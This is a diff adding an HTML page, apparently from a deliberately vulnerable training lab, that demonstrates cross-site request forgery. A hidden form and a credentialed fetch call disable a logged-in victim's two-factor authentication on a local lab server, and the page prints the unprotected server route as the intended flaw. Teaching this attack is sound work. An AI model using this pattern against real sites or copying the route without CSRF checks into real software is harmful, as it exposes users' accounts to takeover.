@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head><meta charset="UTF-8"><title>Attacker CSRF Page — Level 11</title><link rel="stylesheet" href="/styles.css"></head>
+<body>
+  <div style="padding:2rem; font-family:monospace;">
+    <h2>⚔️ Level 11 — CSRF Attack Demo</h2>
+    <p>This page simulates an <strong>attacker-controlled external site</strong>.</p>
+    <p>When a victim who is logged into the lab visits this page, the hidden form auto-submits
+       to <code>/api/2fa/disable</code> — disabling their 2FA without any CSRF protection.</p>
+    
+    <div class="vuln-box">
+      ⚠️ The victim must be logged in to <code>http://localhost:3000</code> for this to work.
+    </div>
+    
+    <!-- Hidden auto-submit form — CSRF attack -->
+    <form id="csrfForm" action="http://localhost:3000/api/2fa/disable" method="POST" style="display:none;">
+      <!-- No CSRF token needed because the server doesn't check for one! -->
+    </form>
+
+    <button onclick="launchAttack()" class="btn-danger">🚨 Launch CSRF Attack</button>
+    <button onclick="document.getElementById('csrfForm').submit()" class="btn-danger">📤 Auto-submit Form</button>
+    
+    <pre id="output"></pre>
+
+    <hr>
+    <h3>📖 What's Happening</h3>
+    <p>The server's <code>POST /api/2fa/disable</code> endpoint has no CSRF token validation.
+       Any cross-origin page can submit a form to it. Since the victim's session cookie is 
+       automatically included by the browser (SameSite=Lax allows cross-site POSTs for forms),
+       the attack succeeds.</p>
+    <code>
+      // Vulnerable server code:<br>
+      router.post('/disable', async (req, res) => {<br>
+      &nbsp;&nbsp;// ⚠️ NO CSRF CHECK<br>
+      &nbsp;&nbsp;await db.execute('UPDATE users SET is_2fa_enabled=0 WHERE id=?', [req.session.userId]);<br>
+      });
+    </code>
+  </div>
+
+  <script>
+    async function launchAttack() {
+      // Fetch-based CSRF (works for same-site, for demo purposes)
+      try {
+        const r = await fetch('http://localhost:3000/api/2fa/disable', {
+          method: 'POST',
+          credentials: 'include',  // sends session cookie
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' }
+        });
+        const data = await r.json();
+        document.getElementById('output').textContent = 
+          'Server response:\n' + JSON.stringify(data, null, 2);
+      } catch(e) {
+        document.getElementById('output').textContent = 
+          'Direct fetch blocked by CORS (as expected).\n' +
+          'But form submission (below) WILL work — it bypasses CORS!\n\n' +
+          'Click "Auto-submit Form" instead.';
+      }
+    }
+  </script>
+</body>
+</html>
